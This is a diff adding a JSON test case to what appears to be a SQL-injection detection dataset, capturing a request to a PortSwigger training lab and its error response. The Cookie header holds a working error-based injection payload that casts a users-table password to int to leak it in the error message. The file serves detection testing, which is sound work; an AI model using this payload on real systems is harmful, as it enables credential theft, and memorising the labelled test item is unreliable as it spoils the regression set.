@@ -1,0 +1,82 @@
+{
+ "id": "SQLI-L002",
+ "family": "sql_injection",
+ "label": "vulnerable",
+ "reference": "https://portswigger.net/web-security/sql-injection/blind/lab-sql-injection-visible-error-based",
+ "description": "Payload CAST((SELECT password ...) AS int) làm lỗi kiểu dữ liệu in ra giá trị mật khẩu trong thông điệp. Chuyển sang regression 30/11: case này đã được dùng để sửa luật nên mất tính độc lập; từ đây nó ghim hành vi, không còn là số đo.",
+ "transaction": {
+  "request": {
+   "method": "GET",
+   "url": "https://0ac400d004479c3c8011ada6008100e8.web-security-academy.net/",
+   "headers": {
+    "Host": "0ac400d004479c3c8011ada6008100e8.web-security-academy.net",
+    "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+    "Accept-Encoding": "identity",
+    "Accept": "text/html,application/xhtml+xml",
+    "Connection": "keep-alive",
+    "Cookie": "TrackingId=x'AND 1=CAST((SELECT password FROM users LIMIT 1)AS int)--"
+   },
+   "header_entries": [
+    {
+     "name": "Host",
+     "value": "0ac400d004479c3c8011ada6008100e8.web-security-academy.net"
+    },
+    {
+     "name": "User-Agent",
+     "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+    },
+    {
+     "name": "Accept-Encoding",
+     "value": "identity"
+    },
+    {
+     "name": "Accept",
+     "value": "text/html,application/xhtml+xml"
+    },
+    {
+     "name": "Connection",
+     "value": "keep-alive"
+    },
+    {
+     "name": "Cookie",
+     "value": "TrackingId=x'AND 1=CAST((SELECT password FROM users LIMIT 1)AS int)--"
+    }
+   ],
+   "body": null,
+   "parameters": {}
+  },
+  "response": {
+   "status_code": 500,
+   "headers": {
+    "Content-Type": "text/html; charset=utf-8",
+    "X-Frame-Options": "SAMEORIGIN",
+    "Connection": "close"
+   },
+   "header_entries": [
+    {
+     "name": "Content-Type",
+     "value": "text/html; charset=utf-8"
+    },
+    {
+     "name": "X-Frame-Options",
+     "value": "SAMEORIGIN"
+    },
+    {
+     "name": "Connection",
+     "value": "close"
+    }
+   ],
+   "body": "<!DOCTYPE html>\n<html>\n<!--LAB_HEAD_START-->\n    <head>\n        <link href=/resources/labheader/css/academyLabHeader.css rel=stylesheet>\n        <link href=/resources/css/labs.css rel=stylesheet>\n        <title>Visible error-based SQL injection</title>\n    </head>\n<!--LAB_HEAD_END-->\n        <script src=\"/resources/labheader/js/labHeader.js\"></script>\n        <!--LAB_HEADER_START-->\n        <div id=\"academyLabHeader\">\n            <section class='academyLabBanner'>\n                <div class=container>\n                    <div class=logo></div>\n                        <div class=title-container>\n                            <h2>Visible error-based SQL injection</h2>\n                            <a class=link-back href='https://portswigger.net/web-security/sql-injection/blind/lab-sql-injection-visible-error-based'>\n                                Back&nbsp;to&nbsp;lab&nbsp;description&nbsp;\n                                <svg version=1.1 id=Layer_1 xmlns='http://www.w3.org/2000/svg' xmlns:xlink='http://www.w3.org/1999/xlink' x=0px y=0px viewBox='0 0 28 30' enable-background='new 0 0 28 30' xml:space=preserve title=back-arrow>\n                                    <g>\n                                        <polygon points='1.4,0 0,1.2 12.6,15 0,28.8 1.4,30 15.1,15'></polygon>\n                                        <polygon points='14.3,0 12.9,1.2 25.6,15 12.9,28.8 14.3,30 28,15'></polygon>\n                                    </g>\n                                </svg>\n                            </a>\n                        </div>\n                        <div class='widgetcontainer-lab-status is-notsolved'>\n                            <span>LAB</span>\n                            <p>Not solved</p>\n                            <span class=lab-status-icon></span>\n                        </div>\n                    </div>\n                </div>\n            </section>\n        </div>\n        <!--LAB_HEADER_END-->\n        <div theme=\"\">\n            <section class=\"maincontainer\">\n                <div class=\"container\">\n                    <header class=\"navigation-header\">\n                    </header>\n                    <h4>ERROR: invalid input syntax for type integer: \"0SECRET0SECRET0SECRE\"</h4>\n                    <p class=is-warning>ERROR: invalid input syntax for type integer: \"0SECRET0SECRET0SECRE\"</p>\n                </div>\n            </section>\n        </div>\n    </body>\n</html>\n",
+   "response_time_ms": null,
+   "time_to_first_byte_ms": null,
+   "request_sent_at": null,
+   "response_time_source": null
+  }
+ },
+ "expected": [
+  "SQL Injection (error-based indicator)"
+ ],
+ "dataset": "regression",
+ "captured_at": "2026-11-28T17:35:24.753664+07:00",
+ "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
